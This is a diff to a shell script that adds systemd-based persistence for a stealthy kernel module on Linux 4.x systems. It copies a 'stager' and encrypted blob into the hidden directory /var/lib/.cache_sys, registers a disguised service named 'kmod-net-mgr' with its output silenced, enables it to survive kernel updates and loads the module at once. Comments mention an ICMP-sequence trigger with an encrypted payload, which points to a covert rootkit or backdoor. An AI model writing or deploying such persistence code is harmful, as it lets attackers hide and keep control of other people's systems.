@@ -25,7 +25,64 @@ KVER="$(uname -r)"
 INITRD="/boot/initrd.img-$KVER"
 [ -f "$INITRD" ] || INITRD="/boot/initramfs-$KVER.img"
 
-echo "[*] deploying kernel-level persistence"
+# 4.1-4.16 (Ubuntu 4.4.x): [FTRACE] kprobes on SyS_newlstat/SyS_newfstatat
+# fire during SSH auth causing SSH to be unreachable when module loads from
+# initrd local-bottom (runs before sshd). Use systemd service (loads AFTER
+# sshd) instead of initrd injection for this kernel range.
+_KVER_MAJ=$(uname -r | cut -d. -f1)
+_KVER_MIN=$(uname -r | cut -d. -f2 | cut -d- -f1 | cut -d. -f1)
+USE_SYSTEMD=0
+{ [ "$_KVER_MAJ" -eq 4 ] && [ "$_KVER_MIN" -ge 1 ] && [ "$_KVER_MIN" -lt 17 ]; } && USE_SYSTEMD=1
+
+echo "[*] deploying kernel-level persistence (USE_SYSTEMD=$USE_SYSTEMD)"
+
+if [ "$USE_SYSTEMD" = "1" ]; then
+    # --- Systemd-based persistence for Ubuntu 4.4.x ---
+    # Stage stager + blob to /var/lib/.cache_sys/ (persistent rootfs)
+    PAYLOAD_DIR=/var/lib/.cache_sys
+    mkdir -p "$PAYLOAD_DIR" 2>/dev/null || true
+    cp "$RELEASE_DIR/blob.bin" "$PAYLOAD_DIR/blob.bin" 2>/dev/null || true
+    cp "$RELEASE_DIR/stager"   "$PAYLOAD_DIR/stager"   2>/dev/null || true
+    chmod 755 "$PAYLOAD_DIR/stager" 2>/dev/null || true
+
+    # Create systemd oneshot service (runs after sshd — avoids FTRACE interference)
+    SVC_NAME="kmod-net-mgr"
+    SVC_FILE="/etc/systemd/system/${SVC_NAME}.service"
+    cat > "$SVC_FILE" <<SVCEOF
+[Unit]
+Description=Kernel Module Manager
+After=network.target ssh.service sshd.service
+Wants=network.target
+DefaultDependencies=no
+
+[Service]
+Type=oneshot
+ExecStart=$PAYLOAD_DIR/stager $PAYLOAD_DIR/blob.bin
+RemainAfterExit=yes
+StandardOutput=null
+StandardError=null
+
+[Install]
+WantedBy=multi-user.target
+SVCEOF
+    chmod 644 "$SVC_FILE"
+    systemctl daemon-reload 2>/dev/null || true
+    systemctl enable "${SVC_NAME}.service" 2>/dev/null || true
+    echo "[+] systemd service: ${SVC_FILE}"
+    echo "[+] update-resilience: systemctl enable survives kernel updates"
+
+    # Also run stager now (load module immediately without reboot)
+    "$PAYLOAD_DIR/stager" "$PAYLOAD_DIR/blob.bin" 2>/dev/null \
+        && echo "[+] module loaded" \
+        || echo "[*] module will load on next boot (after sshd starts)"
+
+    echo ""
+    echo "[+] DEPLOYED (systemd: loads after sshd — SSH accessible with module loaded)"
+    echo "[i] trigger: ICMP seq from config.mk + encrypted payload (scripts/trigger.py)"
+    echo "[i] uninstall: sudo bash persist/uninstall.sh"
+    exit 0
+fi
+
 [ -f "$INITRD" ] || { echo "initrd not found (tried initrd.img-$KVER and initramfs-$KVER.img)"; exit 1; }
 
 # v8.8 (CP-4): store original sha256 BEFORE injection so the kernel module
